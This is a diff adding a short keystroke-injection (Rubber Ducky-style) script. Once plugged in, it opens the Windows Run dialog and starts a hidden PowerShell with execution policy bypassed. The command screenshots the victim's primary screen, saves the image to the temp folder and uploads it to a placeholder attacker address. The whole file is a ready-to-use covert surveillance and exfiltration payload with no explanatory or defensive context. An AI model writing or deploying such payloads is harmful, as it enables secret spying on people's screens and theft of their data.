@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object
+STRING  Drawing.Bitmap
+STRING  $b.Width,$b.Height;$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawi
+STRING ng.Point]::Empty,$b.Size);$f=$env:TEMP+'\sc.png';$bmp.Save($f);$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$f)|Out-Null"
+ENTER
